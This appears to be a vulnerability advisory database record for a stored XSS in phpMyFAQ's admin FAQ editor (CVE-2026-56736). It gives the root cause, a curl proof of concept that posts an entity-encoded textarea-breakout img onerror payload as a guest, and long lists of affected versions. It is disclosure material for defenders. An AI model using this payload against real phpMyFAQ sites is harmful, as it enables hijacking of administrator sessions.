@@ -1,0 +1,538 @@
+advisory_id: GHSA-pgwp-vc7q-cvj3
+datasource_id: github_osv/GHSA-pgwp-vc7q-cvj3
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-pgwp-vc7q-cvj3/GHSA-pgwp-vc7q-cvj3.json
+aliases:
+  - CVE-2026-56736
+summary: |
+  phpMyFAQ has Stored XSS in Admin FAQ Editor via HTML Entity Bypass in Frontend FAQ Submission
+  ### Summary
+  A stored cross-site scripting (XSS) vulnerability in phpMyFAQ allows any unauthenticated user (or low-privileged registered user) to inject arbitrary JavaScript that executes in an administrator's browser when they review or edit a user-submitted FAQ entry. This leads to admin account takeover via session theft. The vulnerability exists because `html_entity_decode()` converts HTML entities into executable HTML after `strip_tags()` has already passed them through, and the admin template renders the content with Twig's `|raw` filter without any output sanitization.
+
+  ### Details
+  **Vulnerable file:** `phpmyfaq/src/phpMyFAQ/Controller/Frontend/Api/FaqController.php` (lines 109-115)
+
+  ```php
+  $answer = Filter::filterVar($data->answer, FILTER_SANITIZE_SPECIAL_CHARS);
+  if ($this->configuration->get(item: 'main.enableWysiwygEditorFrontend')) {
+      $answer = trim(html_entity_decode((string) $answer));
+  }
+  ```
+
+  **Root cause:**
+
+  `Filter::filterVar()` with `FILTER_SANITIZE_SPECIAL_CHARS` internally calls `filterSanitizeString()` which applies `strip_tags()` to remove HTML tags. However, `strip_tags()` only removes **actual HTML tag syntax** (e.g., `<script>`) — it does NOT remove **HTML entities** (e.g., `&lt;script&gt;`).
+
+  When `enableWysiwygEditorFrontend` is `true`, `html_entity_decode()` is subsequently called, which converts the surviving HTML entities into real, executable HTML. No server-side HTML sanitizer (such as the Symfony HtmlSanitizer already used elsewhere in the codebase) is applied before storing the content in the database.
+
+  **Vulnerable sink (admin template):** `phpmyfaq/assets/templates/admin/content/faq.editor.twig` (line 127)
+
+  ```twig
+  <textarea id="editor" name="answer" class="form-control" rows="7"
+            placeholder="{{ 'msgAnswer' | translate }}"
+  >{{ faqData['content'] | raw }}</textarea>
+  ```
+
+  The admin FAQ editor controller (`Administration/FaqController.php`) loads the FAQ content directly from the database and passes it to the template without sanitization:
+
+  ```php
+  $this->faq->getFaq($faqId, null, true);
+  $faqData = $this->faq->faqRecord; // Raw content from DB
+  ```
+
+  **Note:** The public-facing FAQ view IS properly sanitized via `FaqHelper::cleanUpContent()` which uses Symfony HtmlSanitizer. Only the admin edit view is vulnerable.
+
+
+  ### PoC
+  **Prerequisites:**
+  - `main.enableWysiwygEditorFrontend` = `true` (non-default, but commonly enabled for rich-text user FAQ contributions)
+  - `records.allowNewFaqsForGuests` = `true` (DEFAULT value — guests can submit FAQs)
+  - At least one FAQ category must exist
+
+  **Step 1: Inject XSS payload as unauthenticated guest**
+
+  ```bash
+  curl -X POST https://TARGET/api/faq/create \
+    -H 'Content-Type: application/json' \
+    -d '{
+      "name": "Legitimate User",
+      "email": "user@example.com",
+      "question": "How to configure SMTP settings?",
+      "answer": "&lt;/textarea&gt;&lt;img src=x onerror=alert(document.domain)&gt;&lt;textarea&gt;",
+      "lang": "en",
+      "keywords": "smtp email",
+      "rubrik": ["1"],
+      "captcha": "<valid-captcha-or-empty-if-disabled>"
+    }'
+  ```
+
+  Response: `{"success":"Thank you for your suggestion!"}`
+
+  **Processing trace:**
+  1. Input answer: `&lt;/textarea&gt;&lt;img src=x onerror=alert(document.domain)&gt;&lt;textarea&gt;`
+  2. `filterSanitizeString()` → `strip_tags()` finds no actual `<tag>` syntax → string passes through unchanged
+  3. `html_entity_decode()` converts entities → `</textarea><img src=x onerror=alert(document.domain)><textarea>`
+  4. Stored in database as raw executable HTML
+
+  **Step 2: Admin triggers XSS by reviewing the submitted FAQ**
+
+  When an administrator navigates to edit the submitted FAQ entry:
+  ```
+  GET /admin/faq/edit/{faqId}/{lang}
+  ```
+
+  The admin template renders:
+  ```html
+  <textarea id="editor" name="answer" class="form-control" rows="7"
+            placeholder="Answer"
+  ></textarea><img src=x onerror=alert(document.domain)><textarea></textarea>
+  ```
+
+  The `</textarea>` breaks out of the editor textarea element, and the `<img onerror=...>` executes JavaScript immediately in the admin's browser context.
+
+  <img width="1387" height="562" alt="admin stored xss alert poc" src="https://github.com/user-attachments/assets/98d6a40d-1e21-41dc-8705-102876b9cf8a" />
+  <img width="1393" height="805" alt="admin stored xss poc" src="https://github.com/user-attachments/assets/7362a324-e779-4157-be4f-9d35fbe25333" />
+
+
+  **Note:** For logged-in users submitting FAQs, the captcha check is automatically bypassed (`BuiltinCaptcha::checkCaptchaCode()` returns `true` when user is logged in).
+
+
+  ### Impact
+  - **Stored XSS targeting administrators** — every FAQ submission is reviewed by an admin, guaranteeing payload delivery
+  - **Admin account takeover** — attacker can steal session cookies, create new admin accounts, or modify system configuration
+  - **No special privileges required** — default configuration allows guest FAQ submissions (`records.allowNewFaqsForGuests` = `true`)
+  - **Public view is unaffected** — the public FAQ display uses Symfony HtmlSanitizer which strips event handlers; only the admin panel is vulnerable
+impacted_packages:
+  - purl: pkg:composer/thorsten/phpmyfaq
+    affected_versions: vers:composer/<4.2.0-alpha
+    fixed_versions: vers:composer/4.2.0-alpha
+    affected_packages:
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-RC
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-RC2
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-RC3
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-RC4
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-alpha2
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-alpha3
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-beta
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-beta2
+      - pkg:composer/thorsten/phpmyfaq@2.8.0-beta3
+      - pkg:composer/thorsten/phpmyfaq@2.8.0
+      - pkg:composer/thorsten/phpmyfaq@2.8.1
+      - pkg:composer/thorsten/phpmyfaq@2.8.2
+      - pkg:composer/thorsten/phpmyfaq@2.8.3
+      - pkg:composer/thorsten/phpmyfaq@2.8.4
+      - pkg:composer/thorsten/phpmyfaq@2.8.5
+      - pkg:composer/thorsten/phpmyfaq@2.8.6
+      - pkg:composer/thorsten/phpmyfaq@2.8.7
+      - pkg:composer/thorsten/phpmyfaq@2.8.8
+      - pkg:composer/thorsten/phpmyfaq@2.8.9
+      - pkg:composer/thorsten/phpmyfaq@2.8.10
+      - pkg:composer/thorsten/phpmyfaq@2.8.11
+      - pkg:composer/thorsten/phpmyfaq@2.8.12
+      - pkg:composer/thorsten/phpmyfaq@2.8.13
+      - pkg:composer/thorsten/phpmyfaq@2.8.14
+      - pkg:composer/thorsten/phpmyfaq@2.8.15
+      - pkg:composer/thorsten/phpmyfaq@2.8.16
+      - pkg:composer/thorsten/phpmyfaq@2.8.17
+      - pkg:composer/thorsten/phpmyfaq@2.8.18
+      - pkg:composer/thorsten/phpmyfaq@2.8.19
+      - pkg:composer/thorsten/phpmyfaq@2.8.20
+      - pkg:composer/thorsten/phpmyfaq@2.8.21
+      - pkg:composer/thorsten/phpmyfaq@2.8.22
+      - pkg:composer/thorsten/phpmyfaq@2.8.23
+      - pkg:composer/thorsten/phpmyfaq@2.8.24
+      - pkg:composer/thorsten/phpmyfaq@2.8.25
+      - pkg:composer/thorsten/phpmyfaq@2.8.26
+      - pkg:composer/thorsten/phpmyfaq@2.8.27
+      - pkg:composer/thorsten/phpmyfaq@2.8.28
+      - pkg:composer/thorsten/phpmyfaq@2.8.29
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-alpha2
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-alpha3
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-alpha4
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-beta
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-beta2
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-rc
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-rc2
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-rc3
+      - pkg:composer/thorsten/phpmyfaq@2.9.0-rc4
+      - pkg:composer/thorsten/phpmyfaq@2.9.0
+      - pkg:composer/thorsten/phpmyfaq@2.9.1
+      - pkg:composer/thorsten/phpmyfaq@2.9.2
+      - pkg:composer/thorsten/phpmyfaq@2.9.3
+      - pkg:composer/thorsten/phpmyfaq@2.9.4
+      - pkg:composer/thorsten/phpmyfaq@2.9.5
+      - pkg:composer/thorsten/phpmyfaq@2.9.6
+      - pkg:composer/thorsten/phpmyfaq@2.9.7
+      - pkg:composer/thorsten/phpmyfaq@2.9.8
+      - pkg:composer/thorsten/phpmyfaq@2.9.9
+      - pkg:composer/thorsten/phpmyfaq@2.9.10
+      - pkg:composer/thorsten/phpmyfaq@2.9.11
+      - pkg:composer/thorsten/phpmyfaq@2.9.12
+      - pkg:composer/thorsten/phpmyfaq@2.9.13
+      - pkg:composer/thorsten/phpmyfaq@2.10.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-RC
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-RC.2
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-alpha.2
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-alpha.3
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-alpha.4
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-beta
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-beta.2
+      - pkg:composer/thorsten/phpmyfaq@3.0.0-beta.3
+      - pkg:composer/thorsten/phpmyfaq@3.0.0
+      - pkg:composer/thorsten/phpmyfaq@3.0.1
+      - pkg:composer/thorsten/phpmyfaq@3.0.2
+      - pkg:composer/thorsten/phpmyfaq@3.0.3
+      - pkg:composer/thorsten/phpmyfaq@3.0.4
+      - pkg:composer/thorsten/phpmyfaq@3.0.5
+      - pkg:composer/thorsten/phpmyfaq@3.0.6
+      - pkg:composer/thorsten/phpmyfaq@3.0.7
+      - pkg:composer/thorsten/phpmyfaq@3.0.8
+      - pkg:composer/thorsten/phpmyfaq@3.0.9
+      - pkg:composer/thorsten/phpmyfaq@3.0.10
+      - pkg:composer/thorsten/phpmyfaq@3.0.11
+      - pkg:composer/thorsten/phpmyfaq@3.0.12
+      - pkg:composer/thorsten/phpmyfaq@3.1.0-RC
+      - pkg:composer/thorsten/phpmyfaq@3.1.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@3.1.0-alpha.2
+      - pkg:composer/thorsten/phpmyfaq@3.1.0-alpha.3
+      - pkg:composer/thorsten/phpmyfaq@3.1.0-beta
+      - pkg:composer/thorsten/phpmyfaq@3.1.0
+      - pkg:composer/thorsten/phpmyfaq@3.1.1
+      - pkg:composer/thorsten/phpmyfaq@3.1.2
+      - pkg:composer/thorsten/phpmyfaq@3.1.3
+      - pkg:composer/thorsten/phpmyfaq@3.1.4
+      - pkg:composer/thorsten/phpmyfaq@3.1.5
+      - pkg:composer/thorsten/phpmyfaq@3.1.6
+      - pkg:composer/thorsten/phpmyfaq@3.1.7
+      - pkg:composer/thorsten/phpmyfaq@3.1.8
+      - pkg:composer/thorsten/phpmyfaq@3.1.9
+      - pkg:composer/thorsten/phpmyfaq@3.1.10
+      - pkg:composer/thorsten/phpmyfaq@3.1.11
+      - pkg:composer/thorsten/phpmyfaq@3.1.12
+      - pkg:composer/thorsten/phpmyfaq@3.1.13
+      - pkg:composer/thorsten/phpmyfaq@3.1.14
+      - pkg:composer/thorsten/phpmyfaq@3.1.15
+      - pkg:composer/thorsten/phpmyfaq@3.1.16
+      - pkg:composer/thorsten/phpmyfaq@3.1.17
+      - pkg:composer/thorsten/phpmyfaq@3.1.18
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-RC
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-RC.2
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-RC.4
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-beta
+      - pkg:composer/thorsten/phpmyfaq@3.2.0-beta.2
+      - pkg:composer/thorsten/phpmyfaq@3.2.0
+      - pkg:composer/thorsten/phpmyfaq@3.2.1
+      - pkg:composer/thorsten/phpmyfaq@3.2.2
+      - pkg:composer/thorsten/phpmyfaq@3.2.3
+      - pkg:composer/thorsten/phpmyfaq@3.2.4
+      - pkg:composer/thorsten/phpmyfaq@3.2.5
+      - pkg:composer/thorsten/phpmyfaq@3.2.6
+      - pkg:composer/thorsten/phpmyfaq@3.2.7
+      - pkg:composer/thorsten/phpmyfaq@3.2.8
+      - pkg:composer/thorsten/phpmyfaq@3.2.9
+      - pkg:composer/thorsten/phpmyfaq@3.2.10
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-RC
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-RC.2
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-RC.3
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-RC.4
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-RC.5
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-alpha.2
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-alpha.3
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-alpha.4
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-beta
+      - pkg:composer/thorsten/phpmyfaq@4.0.0-beta.2
+      - pkg:composer/thorsten/phpmyfaq@4.0.0
+      - pkg:composer/thorsten/phpmyfaq@4.0.1
+      - pkg:composer/thorsten/phpmyfaq@4.0.2
+      - pkg:composer/thorsten/phpmyfaq@4.0.3
+      - pkg:composer/thorsten/phpmyfaq@4.0.4
+      - pkg:composer/thorsten/phpmyfaq@4.0.5
+      - pkg:composer/thorsten/phpmyfaq@4.0.6
+      - pkg:composer/thorsten/phpmyfaq@4.0.7
+      - pkg:composer/thorsten/phpmyfaq@4.0.8
+      - pkg:composer/thorsten/phpmyfaq@4.0.9
+      - pkg:composer/thorsten/phpmyfaq@4.0.10
+      - pkg:composer/thorsten/phpmyfaq@4.0.11
+      - pkg:composer/thorsten/phpmyfaq@4.0.12
+      - pkg:composer/thorsten/phpmyfaq@4.0.13
+      - pkg:composer/thorsten/phpmyfaq@4.0.14
+      - pkg:composer/thorsten/phpmyfaq@4.0.15
+      - pkg:composer/thorsten/phpmyfaq@4.0.16
+      - pkg:composer/thorsten/phpmyfaq@4.0.18
+      - pkg:composer/thorsten/phpmyfaq@4.0.19
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC.2
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC.4
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC.5
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC.6
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-RC.7
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-alpha
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-alpha.2
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-alpha.3
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-beta
+      - pkg:composer/thorsten/phpmyfaq@4.1.0-beta.2
+      - pkg:composer/thorsten/phpmyfaq@4.1.0
+      - pkg:composer/thorsten/phpmyfaq@4.1.1
+      - pkg:composer/thorsten/phpmyfaq@4.1.2
+      - pkg:composer/thorsten/phpmyfaq@4.1.3
+      - pkg:composer/thorsten/phpmyfaq@4.1.4
+      - pkg:composer/thorsten/phpmyfaq@4.1.5
+      - pkg:composer/thorsten/phpmyfaq@4.1.6
+      - pkg:composer/thorsten/phpmyfaq@4.1.7
+      - pkg:composer/thorsten/phpmyfaq@4.1.8
+      - pkg:composer/thorsten/phpmyfaq@4.1.9
+      - pkg:composer/thorsten/phpmyfaq@4.1.10
+      - pkg:composer/thorsten/phpmyfaq@4.1.11
+      - pkg:composer/thorsten/phpmyfaq@4.1.12
+      - pkg:composer/thorsten/phpmyfaq@4.1.13
+      - pkg:composer/thorsten/phpmyfaq@4.2.0-RC.1
+      - pkg:composer/thorsten/phpmyfaq@4.2.0-RC.2
+      - pkg:composer/thorsten/phpmyfaq@4.2.0-RC.3
+    fixed_packages:
+      - pkg:composer/thorsten/phpmyfaq@4.2.0-alpha
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:composer/phpmyfaq/phpmyfaq
+    affected_versions: vers:composer/<4.2.0-alpha
+    fixed_versions: vers:composer/4.2.0-alpha
+    affected_packages:
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-RC2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-RC3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-RC4
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-alpha2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-alpha3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-beta2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0-beta3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.0
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.1
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.4
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.5
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.6
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.7
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.8
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.9
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.10
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.11
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.12
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.13
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.14
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.15
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.16
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.17
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.18
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.19
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.20
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.21
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.22
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.23
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.24
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.25
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.26
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.27
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.28
+      - pkg:composer/phpmyfaq/phpmyfaq@2.8.29
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-alpha2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-alpha3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-alpha4
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-beta2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-rc
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-rc2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-rc3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0-rc4
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.0
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.1
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.2
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.3
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.4
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.5
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.6
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.7
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.8
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.9
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.10
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.11
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.12
+      - pkg:composer/phpmyfaq/phpmyfaq@2.9.13
+      - pkg:composer/phpmyfaq/phpmyfaq@2.10.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-RC.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-alpha.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-alpha.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-alpha.4
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-beta.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0-beta.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.0
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.1
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.4
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.5
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.6
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.7
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.8
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.9
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.10
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.11
+      - pkg:composer/phpmyfaq/phpmyfaq@3.0.12
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0-alpha.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0-alpha.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.0
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.1
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.4
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.5
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.6
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.7
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.8
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.9
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.10
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.11
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.12
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.13
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.14
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.15
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.16
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.17
+      - pkg:composer/phpmyfaq/phpmyfaq@3.1.18
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-RC.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-RC.4
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0-beta.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.0
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.1
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.2
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.3
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.4
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.5
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.6
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.7
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.8
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.9
+      - pkg:composer/phpmyfaq/phpmyfaq@3.2.10
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-RC.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-RC.3
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-RC.4
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-RC.5
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-alpha.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-alpha.3
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-alpha.4
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0-beta.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.0
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.1
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.3
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.4
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.5
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.6
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.7
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.8
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.9
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.10
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.11
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.12
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.13
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.14
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.15
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.16
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.18
+      - pkg:composer/phpmyfaq/phpmyfaq@4.0.19
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC.4
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC.5
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC.6
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-RC.7
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-alpha
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-alpha.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-alpha.3
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-beta
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0-beta.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.0
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.1
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.3
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.4
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.5
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.6
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.7
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.8
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.9
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.10
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.11
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.12
+      - pkg:composer/phpmyfaq/phpmyfaq@4.1.13
+      - pkg:composer/phpmyfaq/phpmyfaq@4.2.0-RC.1
+      - pkg:composer/phpmyfaq/phpmyfaq@4.2.0-RC.2
+      - pkg:composer/phpmyfaq/phpmyfaq@4.2.0-RC.3
+    fixed_packages:
+      - pkg:composer/phpmyfaq/phpmyfaq@4.2.0-alpha
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/thorsten/phpmyfaq
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/thorsten/phpmyfaq
+        commit: 24b68068747ad632398e3b3bab2989e76e43ef82
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.2'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:L/A:N
+    published_at:
